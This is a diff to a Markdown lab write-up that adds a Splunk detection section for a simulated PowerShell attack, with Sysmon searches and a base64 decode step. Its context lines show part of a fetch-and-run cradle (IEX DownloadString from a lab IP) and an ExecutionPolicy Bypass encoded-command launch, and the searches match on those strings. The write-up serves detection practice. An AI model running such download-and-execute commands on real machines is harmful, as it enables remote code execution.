@@ -81,6 +81,7 @@ echo -n "IEX (New-Object Net.WebClient).DownloadString('http://192.168.20.12:808
 <br>
 
 **Results**:
+
 ![Encoding 'Malicious' Command](../images/make-script-string.png)
 * There should be a long string output, which is the UTF16LE/base64 encoded command to run the script (`updates.ps1`)
 
@@ -140,6 +141,56 @@ powershell.exe -NoProfile -ExecutionPolicy Bypass -NoExit -EncodedCommand <Encod
 <br><br>
 
 ## Detection
+* Time Range Picker in all of these Splunk Searches are set to **In the past 15 minutes**
+
+### In Splunk, see if any PowerShell actions have been done:
+```
+index=sysmon EventCode=1 Image="*\\powershell.exe"
+| table _time, User, ParentImage, CommandLine
+```
+| Line | What it does |
+| :--- | :--- |
+| `index=sysmon EventCode=1` | Filters search for only process creation events from Sysmon |
+| `Image="*\\powershell.exe"` | Makes sure the filepath ends with `"\powershell.exe"` (only PowerShell processes) |
+| `table _time, User, ParentImage, CommandLine` | Displays time of event, who ran it, what launched it (filepath), and the full command |
+
+<br>
+
+**Results:**
+
+![First Suspicious PowerShell Search](../images/powershell-spl-search1.png)
+* The very top row shows the attack event, since the `ParentImage` came from `cmd.exe`, where the attack command took place. It also has a real user `trant` as its `User`, which indicates a real person carried out the action
+* The other two indicate **Windows Background Processes**, as the user is `NT AUTHORITY\SYSTEM` which is what Windows uses for its own tasks/processes. These two events also take place about 4 minutes before the actual attack event.
+
+<br><br>
+
+### Now, check for actual **Suspicious** PowerShell Executions in Splunk:
+```
+index=sysmon EventCode=1 Image="*\\powershell.exe" (CommandLine="* -enc*" OR CommandLine="*ExecutionPolicy Bypass*" OR CommandLine="*DownloadString*")
+| table _time, User, ParentImage, CommandLine
+```
+| Line | What it does |
+| :--- | :--- |
+| `(CommandLine="* -enc*" OR CommandLine="*ExecutionPolicy Bypass*" OR CommandLine="*DownloadString*")` | `CommandLine="* -enc*"` searches for base64-encoded commands which attackers would normally do. `CommandLine="*ExecutionPolicy Bypass*"` checks for commands that are meant to bypass Windows Security policies `CommandLine="*DownloadString*"` is meant to filter for fileless downloads (.NET method meant fetch code from the web server to run it directly to RAM)|
+
+<br>
+
+**Results:**
+
+![Second Suspicious PowerShell Search](../images/powershell-spl-search2.png)
+* Only one row comes out with the **actual attack event**
+* Very similar output to the last search
+* Shows the **full encoded string of the attack**
+
+<br><br>
+
+### Decode the Base64-Encoded String:
+* Decode the string since it is an obvious encoded string within the command using **PowerShell**:
+```bash
+[Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('<Encoded String>'))
+```
+* 
+
 
 
 
